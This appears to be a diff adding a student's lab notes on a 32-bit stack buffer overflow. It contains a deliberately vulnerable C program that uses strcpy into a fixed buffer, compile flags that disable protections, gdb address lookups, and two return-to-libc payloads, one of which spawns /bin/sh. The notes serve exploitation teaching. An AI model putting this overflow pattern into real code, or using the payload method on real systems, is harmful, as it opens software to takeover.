@@ -1,0 +1,62 @@
+PART 2
+
+- MY C CODE
+#include <stdio.h>
+#include <string.h>
+
+char mymsg[] = "Congrats you have accessed printf!\n";
+
+void exploit_me(char *mystring){
+	char buffer[128];
+	char student_ID[] = "20230379";
+	strcpy(buffer,mystring);
+	printf("your string: %s\n", buffer);
+}
+
+int main(int argc, char *argv[]){
+	exploit_me(argv[1]);
+	return 0;
+}
+
+
+
+gcc -m32 -mpreferred-stack-boundary=2 -fno-stack-protector -no-pie vuln.c -o vuln #32 bit elf with canary protection turned off and no PIE value which makes global variables have constant addresses for every run
+
+readelf -l vuln			#shows nonexecutable stack
+
+r $(python3 -c 'print("A"*136 + "B"*4)')		#shows that we need 136 bytes till eip
+
+
+
+SECTION 1:
+
+- we need the address of system, exit, and /bin/sh
+
+print system    gives 0xf7da1360    becomes \x60\xa3\xe0\xf7   in little endian
+p exit		gives 0xf7dfcec0    becomes \xc0\xce\xdf\xf7   in little endian
+i proc map 	to find /bin/sh		gives start address of 0xf7dc9000 of libc and end address of 0xf7fb3000 
+
+find 0xf7dc9000,0xf7fb3000, "/bin/sh"    gives 0xf7f55363 this is address of /bin/sh
+
+
+\x60\xa3\xe0\xf7	system
+\xc0\xce\xdf\xf7	exit
+\x63\x53\xf5\xf7	/bin/sh
+
+
+./vuln $(python3 -c 'import sys; sys.stdout.buffer.write(b"A"*136 + b"\x60\xa3\xe0\xf7"+ b"\xc0\xce\xdf\xf7"+ b"\x63\x53\xf5\xf7")')
+
+
+
+SECTION 2:
+
+p printf
+\x30\x8d\xe1\xf7	printf
+
+p &mymsg
+\x40\xc0\x04\x08	mymessage to print
+
+./vuln $(python3 -c 'import sys; sys.stdout.buffer.write(b"A"*136 + b"\x30\x8d\xe1\xf7"+ b"\xc0\xce\xdf\xf7"+ b"\x40\xc0\x04\x08")')
+
+
+
